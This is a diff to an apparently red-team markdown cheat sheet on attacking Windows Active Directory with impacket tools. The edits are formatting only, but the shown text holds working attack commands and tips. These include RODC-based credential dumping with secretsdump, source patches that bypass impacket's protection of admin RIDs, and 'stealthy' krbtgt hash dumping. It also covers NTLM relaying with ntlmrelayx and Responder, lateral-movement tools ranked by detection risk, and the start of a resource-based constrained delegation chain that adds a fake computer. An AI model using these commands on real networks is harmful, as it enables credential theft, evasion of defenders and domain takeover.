@@ -61,6 +61,7 @@ secretsdump.py -use-keylist -rodcNo XXXXX -rodcKey <krbtgt_XXXXX_aes256> \
 ```
 
 **impacket-specific patches** (source patches, not the general kvno rule above):
+
 - `getAllowedUsersToReplicate()` hardcodes deny for RIDs 500-503. Patch to force specific targets: replace `return targetList` with `return ['Administrator:500']`.
 - `createPartialTGT()` defaults kvno to `self.__keyVersionNumber << 16` (kvno_low = 0) — patch to the correct encoding if `-rodcNo` support is unavailable.
 - RC4-only partial TGTs fail with `KRB_AP_ERR_BAD_INTEGRITY` if domain disabled RC4. Patch etype to `aes256_cts_hmac_sha1_96` and session key length to 32 bytes.
@@ -92,6 +93,7 @@ Administrator:500:aad3b435b51404eeaad3b435b51404ee:8846f7eaee8fb117:::
 ```
 
 **Tricks:**
+
 - Use `-just-dc-ntlm` to skip Kerberos/history, faster on large domains
 - `-just-dc-user krbtgt` for targeted single-user dump (stealthy)
 - `-history` dumps password history hashes for cracking
@@ -191,6 +193,7 @@ ntlmrelayx.py -t smb://TARGET -smb2support -socks
 ```
 
 **Responder + relay setup:**
+
 ```bash
 # Terminal 1 — Responder (no SMB/HTTP)
 sed -i 's/SMB = On/SMB = Off/;s/HTTP = On/HTTP = Off/' /etc/responder/Responder.conf
@@ -269,7 +272,7 @@ atexec.py DOMAIN/admin:pass@TARGET "cmd /c whoami"
 **Lateral movement comparison:**
 
 | Script | Detection risk | Shell type | Binary drop |
-|--------|---------------|-----------|-------------|
+| -------- | --------------- | ----------- | ------------- |
 | psexec | HIGH | Interactive | Yes |
 | wmiexec | MEDIUM | Semi-interactive | No |
 | smbexec | MEDIUM | Semi-interactive | No (service) |
@@ -398,6 +401,7 @@ findDelegation.py DOMAIN/user:pass -dc-ip DC_IP
 ```
 
 **Output interpretation:**
+
 - `Unconstrained` → machine/account caches all TGTs connecting to it
 - `Constrained (Protocol Transition)` → S4U2Self+Proxy, high-value target
 - `Resource-Based` → controlled by resource, target for RBCD attack
@@ -423,6 +427,7 @@ rbcd.py -action read -delegate-to TARGET$ DOMAIN/user:pass -dc-ip DC_IP
 ```
 
 **Full RBCD chain:**
+
 ```bash
 # 1. Add fake computer
 addcomputer.py -computer-name EVIL$ -computer-pass EvilPass -dc-ip DC DOMAIN/user:pass
